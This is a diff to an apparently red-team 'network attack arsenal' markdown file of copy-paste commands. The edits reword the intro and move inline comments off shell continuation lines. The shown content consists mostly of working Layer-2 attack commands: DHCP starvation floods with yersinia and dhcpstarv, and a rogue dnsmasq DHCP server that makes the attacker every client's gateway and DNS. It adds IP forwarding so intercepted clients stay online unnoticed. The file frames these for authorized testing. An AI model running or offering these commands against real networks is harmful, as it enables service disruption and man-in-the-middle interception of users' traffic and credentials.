@@ -1,6 +1,6 @@
 # L2/L3 Network Attack Arsenal — `godmode-network-attacks`
 
-Exhaustive, copy-paste command set for authorized internal/red-team engagements. `SKILL.md` carries the methodology and curated subset; this file is the long tail. **Lab or written-scope segment only.** L2 attacks are disruptive — go targeted, enable forwarding before taking an on-path role, and restore state on teardown.
+Full copy-paste command set for authorized internal/red-team engagements. `SKILL.md` carries the methodology and curated subset; this file is the long tail. **Lab or written-scope segment only.** L2 attacks are disruptive — go targeted, enable forwarding before taking an on-path role, and restore state on teardown.
 
 Legend: replace `eth0`, IPs, and VLAN/group IDs with engagement values. `<me>` = attacker IP.
 
@@ -98,12 +98,13 @@ sudo yersinia dhcp -attack 1 -interface eth0    # DISCOVER flood (spoofed MACs)
 sudo dhcpstarv -i eth0                           # alternative
 
 # Rogue DHCP: hand clients YOU as gateway + DNS
+# option 3 = router -> your box ; option 6 = DNS -> your box ; comments must not sit on a \ continuation line
 sudo dnsmasq -d -i eth0 \
   --dhcp-range=10.0.0.150,10.0.0.200,12h \
-  --dhcp-option=3,10.0.0.254 \                   # option 3 = router -> your box
-  --dhcp-option=6,10.0.0.254 \                   # option 6 = DNS    -> your box
+  --dhcp-option=3,10.0.0.254 \
+  --dhcp-option=6,10.0.0.254 \
   --dhcp-option=15,corp.local
-sudo sysctl -w net.ipv4.ip_forward=1             # keep clients online = stealthy
+sudo sysctl -w net.ipv4.ip_forward=1             # forward traffic so clients keep working
 # Only affects clients leasing AFTER you start; pair with ARP for existing sessions.
 # For the far-less-guarded IPv6 equivalent, see godmode-ipv6-attacks (mitm6).
 ```
